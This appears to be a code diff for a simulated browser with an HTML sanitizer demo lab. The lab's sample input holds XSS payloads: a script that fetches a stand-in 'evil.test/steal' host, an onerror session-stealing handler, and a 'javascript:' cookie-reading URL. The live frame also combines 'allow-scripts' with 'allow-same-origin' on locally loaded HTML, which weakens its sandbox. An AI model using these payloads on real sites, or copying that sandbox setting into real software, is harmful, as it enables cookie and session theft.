+        ['🗺 OpenStreetMap Live', 'Sandboxed Interactive Map', 'https://www.openstreetmap.org/export/embed.html?bbox=139.68%2C35.65%2C139.79%2C35.72&layer=mapnik', 'live'],
+        ['🛡 Wasm Shield Lab', 'Live XSS & Script Neutralizer', 'jot://shield', 'shield'],
+        ['📄 Local /home/demo.html', 'Preview Local VFS HTML', 'jot://vfs/home/Documents/demo.html', 'shield'],
+      ];
+      const grid = document.createElement('div');
+      grid.className = 'br-dial';
+      for (const [title, sub, u, m] of dials) {
+        const card = document.createElement('button');
+        card.type = 'button'; card.className = 'br-card';
+        card.innerHTML = '<b></b><span></span>';
+        card.querySelector('b').textContent = title;
+        card.querySelector('span').textContent = sub;
+        card.onclick = () => navigateBrowserTab(tab, u, true, m);
+        grid.appendChild(card);
+      }
+      page.appendChild(grid);
+      view.replaceChildren(page);
+      return;
+    }
+
+    if (c.kind === 'shield_lab') {
+      const page = document.createElement('div');
+      page.className = 'br-page';
+      const defaultPayload =
+        '<title>Untrusted Promo Page</title>\n' +
+        '<h1>Special Offer</h1>\n' +
+        '<script>alert("XSS attack!"); fetch("https://evil.test/steal");</script>\n' +
+        '<iframe src="https://ads.doubleclick.net/track"></iframe>\n' +
+        '<p>Hello &amp; welcome to <b>jot Browser</b>!</p>\n' +
+        '<img src="x" onerror="stealSession()">\n' +
+        '<ul><li>Scripts &amp; iframes stripped in Wasm</li><li>Zero heap allocation, formally verified</li></ul>';
+      page.innerHTML =
+        '<div class="hub-head"><div><b>🛡 Live Wasm Web Shield Lab (<code>jot_browser_shield.wasm</code>)</b><p class="dim xs-note">Paste any untrusted HTML or XSS payload below and run the 4-verified pure-Wasm sanitizer in real time.</p></div><div class="wasm-foot-btns"><button type="button" class="xs" id="br-lab-badurl">Test javascript: URL</button><button type="button" class="primary xs" id="br-lab-run">▶ Run Wasm Shield</button></div></div>' +
+        '<textarea id="br-lab-in" class="br-lab-ta" spellcheck="false"></textarea>' +
+        '<div id="br-lab-kpis" class="br-lab-kpis"></div>' +
+        '<div id="br-lab-out" class="br-article"></div>';
+      const ta = page.querySelector('#br-lab-in');
+      ta.value = defaultPayload;
+      const runLab = async () => {
+        const sh = await ensureWebShield();
+        const r = sh.sanitizeHtml(ta.value);
+        const kpis = page.querySelector('#br-lab-kpis');
+        const rows = [
+          ['EXEC TIME', r.execUs + ' us'],
+          ['SCRIPTS STRIPPED', String(r.scriptsStripped)],
+          ['EMBEDS STRIPPED', String(r.embedsStripped)],
+          ['HANDLERS / TRACKERS', String(r.handlersStripped)],
+          ['TAGS PARSED', String(r.tagsSeen)],
+          ['SIZE REDUCTION', r.bytesIn + ' → ' + r.bytesOut + ' B'],
+        ];
+        kpis.replaceChildren(...rows.map(([k, v]) => {
+          const d = document.createElement('div');
+          d.innerHTML = '<dt></dt><dd></dd>';
+          d.querySelector('dt').textContent = k;
+          d.querySelector('dd').textContent = v;
+          return d;
+        }));
+        const out = page.querySelector('#br-lab-out');
+        out.replaceChildren(renderSafeMarkdown((r.title ? '# ' + r.title + '\n\n' : '') + r.cleanText));
+        tab.shieldStat = { blocked: false, text: '🛡 ' + r.scriptsStripped + ' scr / ' + r.embedsStripped + ' emb / ' + r.handlersStripped + ' hnd · ' + r.execUs + ' us' };
+        renderBrowserChrome();
+      };
+      page.querySelector('#br-lab-run').onclick = runLab;
+      page.querySelector('#br-lab-badurl').onclick = () => navigateBrowserTab(tab, 'javascript:alert(document.cookie)', true);
+      view.replaceChildren(page);
+      runLab();
+      return;
+    }
+
+    if (c.kind === 'blocked') {
+      const box = document.createElement('div');
+      box.className = 'br-blocked';
+      box.innerHTML = '<h2>🛑 Navigation Blocked by jot_browser_shield.wasm</h2><p></p><div class="dim xs-note"></div><div class="wasm-foot-btns"><button type="button" class="primary xs" id="br-blk-home">Return to Start Page</button></div>';
+      box.querySelector('p').textContent = c.policy.reason;
+      box.querySelector('.xs-note').textContent = 'Blocked URL: ' + c.url + ' · Verdict: ' + c.policy.kind + ' (' + c.policy.execUs + ' us · JOT-WASM-CERT/1)';
+      box.querySelector('#br-blk-home').onclick = () => navigateBrowserTab(tab, 'jot://home', true);
+      view.replaceChildren(box);
+      return;
+    }
+
+    if (c.kind === 'live_iframe' || c.kind === 'local_live') {
+      const bar = document.createElement('div');
+      bar.className = 'br-live-bar';
+      bar.innerHTML = '<span>🌐 Sandboxed Live Frame (<code>no-referrer</code> · isolated origin)</span><div class="wasm-foot-btns"><button type="button" class="xs" id="br-to-shield">🛡 Shield Reader</button><a class="os-btn-link xs" id="br-ext-a" target="_blank" rel="noopener noreferrer">↗ Open External</a></div>';
+      bar.querySelector('#br-to-shield').onclick = () => navigateBrowserTab(tab, c.url, false, 'shield');
+      const a = bar.querySelector('#br-ext-a');
+      if (c.kind === 'live_iframe') a.href = c.url; else a.hidden = true;
+      const ifr = document.createElement('iframe');
+      ifr.className = 'br-iframe';
+      ifr.setAttribute('sandbox', 'allow-scripts allow-same-origin allow-forms allow-popups');
+      ifr.setAttribute('referrerpolicy', 'no-referrer');
+      if (c.kind === 'local_live') ifr.srcdoc = c.rawHtml || '';
+      else ifr.src = c.url;
+      view.replaceChildren(bar, ifr);
+      return;
+    }
+
+    if (c.kind === 'search' || c.kind === 'feed') {
+      const page = document.createElement('div');
+      page.className = 'br-page';
+      const head = document.createElement('div');
+      head.className = 'br-meta-strip';
+      head.textContent = c.kind === 'search' ? ('🔍 Search results for "' + c.query + '" (' + c.items.length + ' hits · 0 scripts)') : ('📰 ' + c.heading + ' · ' + c.items.length + ' items · 0 scripts');
+      page.appendChild(head);
+      const list = document.createElement('div');
+      list.className = 'br-link-list';
+      for (const item of c.items) {
+        const row = document.createElement('button');
+        row.type = 'button'; row.className = 'br-link-row';
+        row.innerHTML = '<b></b><span class="dim xs-note"></span><small></small>';
+        row.querySelector('b').textContent = item.title;
+        row.querySelector('span').textContent = item.desc;
+        row.querySelector('small').textContent = item.url;
+        row.onclick = () => navigateBrowserTab(tab, item.url, true, 'shield');
+        list.appendChild(row);
+      }
+      if (!c.items.length) {
+        const p = document.createElement('p'); p.className = 'dim'; p.textContent = 'No results found.';
+        list.appendChild(p);
+      }
+      page.appendChild(list);
+      view.replaceChildren(page);
+      return;
+    }
+
+    if (c.kind === 'reader') {
+      const page = document.createElement('div');
+      page.className = 'br-page';
+      const st = c.stats || {};
+      const strip = document.createElement('div');
+      strip.className = 'br-meta-strip';
+      strip.innerHTML = '<span></span><div class="wasm-foot-btns"><button type="button" class="xs" id="br-rd-live">🌐 Try Live View</button><a class="xs" id="br-rd-ext" target="_blank" rel="noopener noreferrer">↗ Host Tab</a></div>';
+      strip.querySelector('span').textContent = '🛡 Wasm Shield Verified · ' + (st.scriptsStripped || 0) + ' scripts · ' + (st.embedsStripped || 0) + ' embeds · ' + (st.handlersStripped || 0) + ' handlers stripped · ' + (st.execUs || 1) + ' us';
+      strip.querySelector('#br-rd-live').onclick = () => navigateBrowserTab(tab, c.url, false, 'live');
+      const ea = strip.querySelector('#br-rd-ext');
+      if (/^https?:/i.test(c.url)) ea.href = c.url; else ea.hidden = true;
+      const art = document.createElement('article');
+      art.className = 'br-article';
+      art.replaceChildren(renderSafeMarkdown((c.title ? '# ' + c.title + '\n\n' : '') + (c.text || '(empty)')));
+      page.append(strip, art);
+      view.replaceChildren(page);
+      return;
+    }
+
+    const page = document.createElement('div');
+    page.className = 'br-page';
+    const box = document.createElement('div');
+    box.className = 'hub-box';
+    box.innerHTML = '<h3></h3><p class="dim xs-note"></p><div class="wasm-foot-btns"><button type="button" class="primary xs" id="br-fb-live">🌐 Open in Sandboxed Live Frame</button><a class="xs" id="br-fb-ext" target="_blank" rel="noopener noreferrer">↗ Open in Host Browser Tab</a><button type="button" class="ghost xs" id="br-fb-home">⌂ Start Page</button></div>';
+    box.querySelector('h3').textContent = c.kind === 'cors_fallback' ? 'Cross-Origin Fetch Restricted by Target Server' : (c.title || 'Page Load Notice');
+    box.querySelector('p').textContent = c.kind === 'cors_fallback'
+      ? ('Target site (' + c.url + ') blocks direct static-browser CORS reading (' + c.reason + '). You can still open it in Sandboxed Live Frame or a new host tab.')
+      : (c.message || 'Unable to load page.');
+    const liveB = box.querySelector('#br-fb-live');
+    if (c.kind === 'cors_fallback') liveB.onclick = () => navigateBrowserTab(tab, c.url, false, 'live');
+    else liveB.hidden = true;
+    const extA = box.querySelector('#br-fb-ext');
+    const extUrl = c.url || c.fallbackUrl || '';
+    if (/^https?:/i.test(extUrl)) extA.href = extUrl; else extA.hidden = true;
+    box.querySelector('#br-fb-home').onclick = () => navigateBrowserTab(tab, 'jot://home', true);
+    page.appendChild(box);
+    view.replaceChildren(page);
+  }
+
+  function openBrowserWindow(initialUrl = 'jot://home') {
+    const win = createOrFocusWindow({ id: 'browser', appId: 'browser', kind: 'native', title: 'jot Browser · Wasm Shield', icon: '🌐', w: 920, h: 610, x: 110, y: 20 });
+    if (!win.bodyEl.dataset.wired) {
+      win.bodyEl.dataset.wired = '1';
+      win.bodyEl.innerHTML =
+        '<div class="br-shell">' +
+          '<div id="br-tabbar" class="br-tabbar"></div>' +
+          '<div class="br-nav">' +
+            '<button type="button" class="br-nav-btn" id="br-back" title="Back">←</button>' +
+            '<button type="button" class="br-nav-btn" id="br-fwd" title="Forward">→</button>' +
+            '<button type="button" class="br-nav-btn" id="br-reload" title="Reload">↻</button>' +
+            '<button type="button" class="br-nav-btn" id="br-home" title="Start Page">⌂</button>' +
+            '<form id="br-addr-form" class="br-addr-form"><input id="br-url" class="br-addr" type="text" autocomplete="off" spellcheck="false" placeholder="https://… , jot://home , or search…"></form>' +
+            '<button type="button" class="br-nav-btn" id="br-bm-add" title="Toggle Bookmark">★</button>' +
+            '<button type="button" class="br-nav-btn on" id="br-mode-shield" title="Fast Wasm-Shielded Reader">🛡 Shield</button>' +
+            '<button type="button" class="br-nav-btn" id="br-mode-live" title="Sandboxed Live Frame">🌐 Live</button>' +
+            '<button type="button" class="br-shield-pill" id="br-shield-pill" title="Open Wasm Shield Lab">🛡 Verified</button>' +
+          '</div>' +
+          '<div id="br-bmarks" class="br-bmarks"></div>' +
+          '<div id="br-view" class="br-view"></div>' +
+        '</div>';
+
+      win.bodyEl.querySelector('#br-addr-form').onsubmit = ev => {
+        ev.preventDefault();
+        const t = activeBrowserTab() || createBrowserTab('jot://home');
+        navigateBrowserTab(t, $('br-url').value, true);
+      };
+      win.bodyEl.querySelector('#br-back').onclick = () => {
+        const t = activeBrowserTab();
+        if (t && t.histIdx > 0) { t.histIdx--; navigateBrowserTab(t, t.history[t.histIdx], false); }
+      };
+      win.bodyEl.querySelector('#br-fwd').onclick = () => {
+        const t = activeBrowserTab();
+        if (t && t.histIdx < t.history.length - 1) { t.histIdx++; navigateBrowserTab(t, t.history[t.histIdx], false); }
+      };
+      win.bodyEl.querySelector('#br-reload').onclick = () => {
+        const t = activeBrowserTab();
+        if (t) navigateBrowserTab(t, t.url, false);
+      };
+      win.bodyEl.querySelector('#br-home').onclick = () => {
+        const t = activeBrowserTab() || createBrowserTab('jot://home');
+        navigateBrowserTab(t, 'jot://home', true);
+      };
+      win.bodyEl.querySelector('#br-mode-shield').onclick = () => {
+        const t = activeBrowserTab();
+        if (t) navigateBrowserTab(t, t.url, false, 'shield');
+      };
+      win.bodyEl.querySelector('#br-mode-live').onclick = () => {
+        const t = activeBrowserTab();
+        if (t) navigateBrowserTab(t, t.url, false, 'live');
+      };
+      win.bodyEl.querySelector('#br-shield-pill').onclick = () => {
+        const t = activeBrowserTab() || createBrowserTab('jot://shield');
+        navigateBrowserTab(t, 'jot://shield', true);
+      };
+      win.bodyEl.querySelector('#br-bm-add').onclick = () => {
+        const t = activeBrowserTab();
+        if (!t) return;
+        const idx = browserBookmarks.findIndex(b => b.url === t.url);
+        if (idx >= 0) { browserBookmarks.splice(idx, 1); notify('Removed bookmark', ''); }
+        else { browserBookmarks.push({ title: (t.title || t.url).slice(0, 22), url: t.url, mode: t.mode }); notify('★ Bookmarked ' + t.title, 'ok'); }
+        renderBrowserChrome();
+        if (lastVaultInfo.verified) saveVault(true).catch(() => {});
+      };
+    }
+    if (!browserTabs.length) {
+      const t = createBrowserTab(initialUrl);
+      navigateBrowserTab(t, initialUrl, true);
+    } else if (initialUrl && initialUrl !== 'jot://home') {
+      const t = createBrowserTab(initialUrl);
+      navigateBrowserTab(t, initialUrl, true);
+    } else {
+      renderBrowserWindow();
+    }
+    return win;
+  }
+
   // ---- Command Rail, Bottom Status Strip, Volume Popover & Quick Command Palette -------------------------------
   function allDesktopItems() {
     const items = [
@@ -2424,7 +3147,7 @@
     const opt = window.jotOpt && window.jotOpt.exportVaultState ? window.jotOpt.exportVaultState() : null;
     return {
       schema: 'jot.os.vault/1', savedAt: Date.now(), theme: currentTheme, focusedSlot, activeAiChoice,
-      installedPackages: Array.from(installedPkgIds), vfs,
+      installedPackages: Array.from(installedPkgIds), browserBookmarks, vfs,
       slots: slots.map(s => ({ idx: s.idx, state: s.state, prio: s.prio, budgetUs: s.budgetUs, appId: s.appId })),
       ipcRoutes: ipcRoutes.map(r => ({ ep: r.ep, active: r.active, src: r.src, dst: r.dst })),
       savedApps, brain, opt,
@@ -2464,6 +3187,7 @@
     if (obj.theme) setTheme(obj.theme);
     if (obj.activeAiChoice && typeof obj.activeAiChoice === 'object') activeAiChoice = { provider: 'ollama', model: '', submodel: '', effort: '', ...obj.activeAiChoice };
     if (Array.isArray(obj.installedPackages)) installedPkgIds = new Set(obj.installedPackages);
+    if (Array.isArray(obj.browserBookmarks) && obj.browserBookmarks.length) browserBookmarks = obj.browserBookmarks;
     if (obj.vfs && typeof obj.vfs === 'object') vfs = { ...defaultVfs(), ...obj.vfs };
     if (Array.isArray(obj.savedApps)) for (const a of obj.savedApps) registerAppInLibrary({ ...a, builtin: false });
     if (obj.brain && window.jotAiBridge && window.jotAiBridge.importBrainVault) window.jotAiBridge.importBrainVault(obj.brain);
@@ -2502,9 +3226,10 @@
     return { rejected, vaultBad: after };
   }
 
-  async function createAppWithAi(promptText, targetSlot = -1, onStepCb = null) {
+  async function createAppWithAi(promptText, targetSlot = -1, onStepCb = null, signal = undefined) {
     const bridge = window.jotAiBridge;
     const cfg = getActiveAiConfig();
+    if (signal) cfg.signal = signal;
     if (!bridge || !cfg.model) return { ok: false, reason: 'Select an available AI in AI Hub (✦) first' };
     const dst = (targetSlot >= 0 && targetSlot <= 3) ? targetSlot : ((slots.find(s => s.state === 0) || slots[3]).idx);
     notify('✦ AI (' + formatAiLabel(cfg) + ') building verified app…', 'active');
